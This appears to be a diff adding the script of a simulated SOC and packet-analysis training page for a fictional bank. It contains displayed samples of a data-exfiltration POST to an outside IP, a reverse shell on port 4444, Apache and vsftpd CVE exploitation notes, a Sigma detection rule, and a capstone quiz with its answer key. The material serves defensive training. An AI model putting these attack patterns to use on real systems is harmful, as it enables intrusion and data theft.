+      body.innerHTML = `<span style="color:#ff3b30">POST /api/exfil HTTP/1.1
+Host: 185.44.21.8:8080
+X-Exfil-Token: 98a72cf1
+
+[{"account": "4401-9821-0021", "balance": 184500.00}]</span>`;
+    }
+  }
+};
+
+const P11 = {
+  runTlsHandshake: function() {
+    document.getElementById('p11TlsBody').innerHTML = `1. [ClientHello] TLS 1.3 | Cipher: TLS_AES_256_GCM_SHA384 | SNI: login.finbank.training
+2. [ServerHello] KeyShare: Curve25519 | Selected Cipher: TLS_AES_256_GCM_SHA384
+3. [Encrypted Extensions & Certificate] CN=finbank.training, Issuer=Let's Encrypt
+4. [Finished] Symmetric session keys derived
+5. [Encrypted Application Data] 1,420 bytes payload (Contents opaque, metadata observable: Flow timing, packet size distribution)`;
+  }
+};
+
+/* Phase 12, 13, 14 */
+const P12 = {
+  runDora: function() {
+    document.getElementById('p12Out').innerHTML = '1. DHCP Discover (Broadcast 255.255.255.255:67)<br>2. DHCP Offer (10.10.20.15 offered by 10.10.20.1)<br>3. DHCP Request (Client confirms lease)<br>4. DHCP ACK (Gateway: 10.10.20.1, DNS: 10.10.20.1, Lease: 86400s)';
+  }
+};
+const P13 = {
+  testIcmp: function() {
+    document.getElementById('p13Out').innerHTML = '<span style="color:#34d399">Echo Request (Type 8, Code 0, Identifier=0x12a1, Seq=1)</span><br><span style="color:#29d3ff">Echo Reply (Type 0, Code 0, TTL=64, Round-trip=0.42ms)</span><br><span style="color:var(--muted)">Payload: "abcdefghijklmnopqrstuvwabcdefghi" (Standard 32-byte test pattern)</span>';
+  }
+};
+const P14 = {
+  simulateSmb: function() {
+    document.getElementById('p14Out').innerHTML = '<span style="color:#ff3b30">[ALERT] SMB2 Tree Connect to \\10.10.20.10\\ADMIN$ by finance01.<br>File Opened: C$\\Windows\\System32\\cmd.exe (Potential Lateral Movement / PsExec execution)</span>';
+  }
+};
+
+/* Phase 16 – 18: Interactive Wireshark */
+const SAMPLE_PACKETS = [
+  {no:1, time:"0.000000", src:"10.10.20.15", dst:"10.10.20.10", proto:"TCP", len:66, info:"51542 → 443 [SYN] Seq=0 Win=65535 Len=0 MSS=1460", tree:"Frame 1: 66 bytes on wire\n  Ethernet II, Src: 00:50:56:c0:00:08, Dst: 00:0c:29:84:11:ae\n  Internet Protocol Version 4, Src: 10.10.20.15, Dst: 10.10.20.10\n  Transmission Control Protocol, Src Port: 51542, Dst Port: 443, Flags: 0x002 (SYN)", bytes:"0000  00 0c 29 84 11 ae 00 50 56 c0 00 08 08 00 45 00\n0010  00 34 41 f2 40 00 40 06 83 e1 0a 0a 14 0f 0a 0a\n0020  14 0a c9 56 01 bb 00 00 00 00 00 00 00 00 80 02"},
+  {no:2, time:"0.001240", src:"10.10.20.10", dst:"10.10.20.15", proto:"TCP", len:66, info:"443 → 51542 [SYN, ACK] Seq=0 Ack=1 Win=65535 Len=0", tree:"Frame 2: 66 bytes on wire\n  Ethernet II, Src: 00:0c:29:84:11:ae, Dst: 00:50:56:c0:00:08\n  Internet Protocol Version 4, Src: 10.10.20.10, Dst: 10.10.20.15\n  Transmission Control Protocol, Src Port: 443, Dst Port: 51542, Flags: 0x012 (SYN, ACK)", bytes:"0000  00 50 56 c0 00 08 00 0c 29 84 11 ae 08 00 45 00\n0010  00 34 81 20 40 00 40 06 44 b3 0a 0a 14 0a 0a 0a"},
+  {no:3, time:"0.001420", src:"10.10.20.15", dst:"10.10.20.10", proto:"TCP", len:54, info:"51542 → 443 [ACK] Seq=1 Ack=1 Win=65535 Len=0", tree:"Frame 3: 54 bytes on wire\n  Ethernet II, Src: 00:50:56:c0:00:08, Dst: 00:0c:29:84:11:ae\n  Transmission Control Protocol, Flags: 0x010 (ACK)", bytes:"0000  00 0c 29 84 11 ae 00 50 56 c0 00 08 08 00 45 00"},
+  {no:4, time:"0.003110", src:"10.10.20.15", dst:"10.10.20.10", proto:"TLSv1.3", len:512, info:"Client Hello (SNI: login.finbank.training)", tree:"Frame 4: 512 bytes on wire\n  Transport Layer Security, TLSv1.3 Record Layer: Handshake Protocol: Client Hello\n    Server Name: login.finbank.training", bytes:"0000  00 0c 29 84 11 ae 00 50 56 c0 00 08 08 00 45 00\n0010  02 00 41 f3 40 00 40 06 82 15 0a 0a 14 0f 0a 0a"},
+  {no:5, time:"0.012480", src:"10.10.20.15", dst:"10.10.20.1", proto:"DNS", len:82, info:"Standard query 0x12a4 A login.finbank.training", tree:"Frame 5: 82 bytes on wire\n  Domain Name System (query)\n    Queries: login.finbank.training: type A, class IN", bytes:"0000  00 50 56 ea 32 01 00 50 56 c0 00 08 08 00 45 00"},
+  {no:6, time:"0.018900", src:"10.10.20.15", dst:"10.10.20.10", proto:"SMB2", len:142, info:"Tree Connect Request Tree: \\\\10.10.20.10\\ADMIN$", tree:"Frame 6: 142 bytes on wire\n  SMB2 (Server Message Block Protocol Version 2)\n    Tree Connect Request (0x03): Path: \\\\10.10.20.10\\ADMIN$", bytes:"0000  00 0c 29 84 11 ae 00 50 56 c0 00 08 08 00 45 00"}
+];
+
+const WS = {
+  activeFilter: '',
+  render: function() {
+    const tbody = document.getElementById('wsTableBody');
+    tbody.innerHTML = '';
+    SAMPLE_PACKETS.forEach((p, idx) => {
+      if (WS.activeFilter) {
+        const f = WS.activeFilter.toLowerCase();
+        if (f === 'dns' && p.proto !== 'DNS') return;
+        if (f === 'http' && p.proto !== 'HTTP') return;
+        if (f.includes('443') && !p.info.includes('443')) return;
+        if (f.includes('syn') && !p.info.includes('SYN')) return;
+      }
+      const tr = document.createElement('tr');
+      tr.innerHTML = `<td>${p.no}</td><td>${p.time}</td><td>${p.src}</td><td>${p.dst}</td><td><span style="color:${p.proto==='DNS'?'#34d399':p.proto.includes('TLS')?'#a855f7':p.proto==='SMB2'?'#ff3b30':'#29d3ff'};font-weight:bold;">${p.proto}</span></td><td>${p.len}</td><td>${p.info}</td>`;
+      tr.onclick = function() {
+        document.querySelectorAll('#wsTableBody tr').forEach(r => r.classList.remove('active'));
+        tr.classList.add('active');
+        WS.selectPacket(idx);
+      };
+      tbody.appendChild(tr);
+    });
+    if (tbody.children.length > 0) tbody.children[0].click();
+  },
+  selectPacket: function(idx) {
+    const p = SAMPLE_PACKETS[idx];
+    document.getElementById('wsPacketTree').innerHTML = `<pre style="margin:0;font-family:inherit;line-height:1.6;">${p.tree}</pre>`;
+    document.getElementById('wsPacketBytes').textContent = p.bytes;
+  },
+  applyFilter: function() {
+    WS.activeFilter = document.getElementById('wsFilterInput').value.trim();
+    WS.render();
+  },
+  clearFilter: function() {
+    document.getElementById('wsFilterInput').value = '';
+    WS.activeFilter = '';
+    WS.render();
+  }
+};
+WS.render();
+
+/* Phase 19 & 20 */
+const P19 = {
+  followStream: function() {
+    document.getElementById('p19StreamBody').innerHTML = `<span style="color:#ff6b61">POST /api/customer/login HTTP/1.1
+Host: finbank.training
+User-Agent: Mozilla/5.0
+Content-Type: application/json
+Content-Length: 42
+
+{"user": "finance01", "pass": "Secret99!"}</span>
+
+<span style="color:#29d3ff">HTTP/1.1 200 OK
+Date: Mon, 25 Aug 2026 05:20:00 GMT
+Content-Type: application/json
+Set-Cookie: session=standard_user_1001
+
+{"status": "authenticated", "role": "finance_operator"}</span>`;
+  }
+};
+
+const P20 = {
+  loadCase: function(type) {
+    const el = document.getElementById('p20DiagOut');
+    if (type === 'loss') {
+      el.innerHTML = '<strong style="color:var(--amber)">Diagnostic: TCP Spurious Retransmission</strong><br>Packet #14 Seq=1461 lost in transit. Client waited RTO timer (200ms) and retransmitted segment. Server replied with Ack=2921.';
+    } else if (type === 'dupack') {
+      el.innerHTML = '<strong style="color:var(--cyan)">Diagnostic: Fast Retransmit (3x Duplicate ACKs)</strong><br>Receiver received out-of-order segment and repeatedly ACKed expected Seq 1461. Sender triggered immediate fast retransmit without waiting for RTO timeout.';
+    } else {
+      el.innerHTML = '<strong style="color:var(--accent)">Diagnostic: Hard Reset (RST Flag = 1)</strong><br>Client attempted connection to 10.10.20.10:23 (Telnet). No service listening on port 23 -> Server OS kernel returned RST/ACK to reject connection.';
+    }
+  }
+};
+
+const P23 = {
+  detectAnomalies: function() {
+    document.getElementById('p23AnomalyResult').innerHTML = '✓ 3 Anomalies Detected:<br>1. High-Entropy DNS TXT Query (Tunneling)<br>2. Inbound Connection to TCP 4444 (Metasploit Shell)<br>3. SMB Tree Connect to \\ADMIN$ from unprivileged endpoint';
+  }
+};
+
+/* Phase 24 – 28: Role Operations */
+function switchRole(role) {
+  document.querySelectorAll('.role-tab').forEach(t => t.classList.remove('active'));
+  document.querySelectorAll('.role-panel').forEach(p => p.classList.remove('active'));
+  event.target.classList.add('active');
+  document.getElementById('panel-' + role).classList.add('active');
+}
+
+const RoleOps = {
+  socContain: function(action) {
+    const log = document.getElementById('socTriageLog');
+    if (action === 'isolate') {
+      log.innerHTML = '<span style="color:#34d399">[SLA MET] Endpoint 10.10.20.15 successfully isolated via EDR agent. Network connectivity severed except for SOC management console.</span>';
+    } else if (action === 'kill') {
+      log.innerHTML = '<span style="color:#f59e0b">[CONTAINED] Process PID 4812 (cmd.exe listening on 4444) terminated.</span>';
+    } else {
+      log.innerHTML = '<span style="color:#ff3b30">[WARNING] Marked false positive. However, packet analysis confirms interactive shell! Re-evaluate triage.</span>';
+    }
+  },
+  runNmap: function() {
+    document.getElementById('vaptScanOut').innerHTML = `PORT     STATE SERVICE       VERSION
+21/tcp   open  ftp           vsftpd 2.3.4 (VULNERABLE - Backdoor CVE-2011-2523)
+22/tcp   open  ssh           OpenSSH 8.9p1
+80/tcp   open  http          Apache httpd 2.4.49 (CVE-2021-41773 Path Traversal)
+443/tcp  open  https         Apache httpd 2.4.49 (TLS 1.3)
+445/tcp  open  netbios-ssn   Samba smbd 4.15.5
+8080/tcp open  http-proxy    FinBank Customer Portal (Node.js)`;
+    document.getElementById('vaptVulnOut').innerHTML = '<strong style="color:var(--accent)">CRITICAL FINDINGS:</strong><br>1. vsftpd 2.3.4 Backdoor (CVE-2011-2523 - CVSS 9.8)<br>2. Apache 2.4.49 Path Traversal & RCE (CVE-2021-41773 - CVSS 9.8)<br>3. SMB signing not required (Relay attack risk)';
+  },
+  applyFwRule: function() {
+    const z = document.getElementById('fwSrcZone').value;
+    const p = document.getElementById('fwDstPort').value;
+    const a = document.getElementById('fwAction').value;
+    document.getElementById('fwRuleLog').innerHTML += `<br><span style="color:#34d399">Rule Added: ${a} ${z} -> DEST PORT ${p} (TCP/UDP)</span>`;
+  },
+  generateSigma: function() {
+    document.getElementById('sigmaRuleOut').innerHTML = `title: Suspicious Non-Standard Port Outbound Beaconing
+status: production
+logsource:
+    category: network_traffic
+detection:
+    selection:
+        DestinationPort: [4444, 8443, 8088]
+        Initiator: true
+    condition: selection
+level: high`;
+  },
+  runAudit: function() {
+    document.getElementById('grcAuditOut').innerHTML = '<span style="color:#ff3b30">NON-COMPLIANT GAPS FOUND:</span><br>• PCI-DSS Req 1.2: FTP (Port 21) cleartext service active in Cardholder Network.<br>• NIST CM-7: Telnet and legacy SMB v1 listeners enabled on core servers.<br>Remediation: Disable port 21/23 and enforce TLS 1.3.';
+  }
+};
+
+/* Phase 29: Missions */
+let missionTimer = 60;
+let missionInterval = null;
+const Missions = {
+  start: function() {
+    missionTimer = 60;
+    if (missionInterval) clearInterval(missionInterval);
+    missionInterval = setInterval(() => {
+      missionTimer--;
+      document.getElementById('pressureTimer').textContent = '⏳ SLA: ' + missionTimer + 's';
+      if (missionTimer <= 0) {
+        clearInterval(missionInterval);
+        document.getElementById('pressureTimer').textContent = '❌ SLA BREACHED';
+        document.getElementById('missionFeedback').textContent = 'SLA Timed Out! Ransomware worm spread across 14 internal endpoints.';
+      }
+    }, 1000);
+
+    const opts = [
+      {t: "Block TCP 445 on Internal Segment Firewall & Isolate 10.10.20.15", ok: true},
+      {t: "Restart the web server to clear network sockets", ok: false},
+      {t: "Send a ping request to 10.10.20.15 to verify latency", ok: false}
+    ];
+    document.getElementById('missionOpts').innerHTML = opts.map((o, idx) => `
+      <button onclick="Missions.answer(${o.ok})">${o.t}</button>
+    `).join('');
+  },
+  answer: function(ok) {
+    clearInterval(missionInterval);
+    const fb = document.getElementById('missionFeedback');
+    if (ok) {
+      fb.style.color = '#34d399';
+      fb.textContent = '✓ MISSION SUCCESS! Rapid firewall segmentation arrested the SMB worm within SLA.';
+      document.getElementById('pressureTimer').textContent = '✅ SLA MET';
+    } else {
+      fb.style.color = '#ff3b30';
+      fb.textContent = '❌ MISSION FAILED: Incorrect containment action. The lateral worm continued propagating.';
+    }
+  }
+};
+
+/* Phase 30: Capstone */
+const CAPSTONE_QS = [
+  {q: "1. What is the primary Initial Access port observed?", opts: ["TCP 80 (Apache RCE)", "UDP 53 (DNS)", "TCP 23 (Telnet)"], a: 0},
+  {q: "2. Which port did the attacker use for C2 interactive shell?", opts: ["TCP 443", "TCP 4444", "UDP 123"], a: 1},
+  {q: "3. What protocol was leveraged for internal lateral movement?", opts: ["SMB (TCP 445)", "FTP (TCP 21)", "BGP (TCP 179)"], a: 0},
+  {q: "4. Which technique exfiltrated financial customer records?", opts: ["DNS Tunneling (TXT records)", "HTTP POST to 185.44.21.8", "ICMP Echo"], a: 1}
+];
+const Capstone = {
+  render: function() {
+    const el = document.getElementById('capstoneQuestions');
+    el.innerHTML = CAPSTONE_QS.map((item, i) => `
+      <div style="font-size:11.5px;margin-bottom:6px;">
+        <strong>${item.q}</strong>
+        <div style="display:flex;gap:6px;margin-top:4px;">
+          ${item.opts.map((opt, oi) => `
+            <button class="quiz-opt" style="margin:0;padding:4px 8px;font-size:11px;" onclick="Capstone.select(${i}, ${oi}, this)">${opt}</button>
+          `).join('')}
+        </div>
+      </div>
+    `).join('');
+  },
+  answers: {},
+  select: function(qi, oi, btn) {
+    Capstone.answers[qi] = oi;
+    btn.parentElement.querySelectorAll('button').forEach(b => b.style.borderColor = 'var(--border)');
+    btn.style.borderColor = 'var(--cyan)';
+  },
+  submitReport: function() {
+    let score = 0;
+    CAPSTONE_QS.forEach((item, i) => {
+      if (Capstone.answers[i] === item.a) score++;
+    });
+    const pct = Math.round((score / CAPSTONE_QS.length) * 100);
+    document.getElementById('capstoneVerdict').innerHTML = `<span style="color:${pct>=75?'#34d399':'#ff3b30'};font-weight:bold;font-size:14px;">INVESTIGATION SCORE: ${pct}% (${score}/${CAPSTONE_QS.length})</span><br><br>
+<strong>Incident Root Cause Analysis:</strong><br>
+1. <strong>Initial Access:</strong> Exploitation of Apache Path Traversal (CVE-2021-41773) on TCP/80.<br>
+2. <strong>C2 Execution:</strong> Reverse shell established to 185.44.21.8 on TCP/4444.<br>
+3. <strong>Lateral Movement:</strong> Credential dumping followed by SMB2 Tree Connect (TCP/445) to internal database.<br>
+4. <strong>Exfiltration:</strong> 184KB of financial customer data posted via HTTP to external threat actor infrastructure.<br>
+5. <strong>Containment Verdict:</strong> ${pct>=75?'EXCELLENT FORENSIC RECONSTRUCTION — DEFUSED & REPORTED':'GAPS IN INVESTIGATION — REVIEW WIRESHARK STREAMS'}`;
+  }
+};
+Capstone.render();
+</script>
+</body>
+</html>
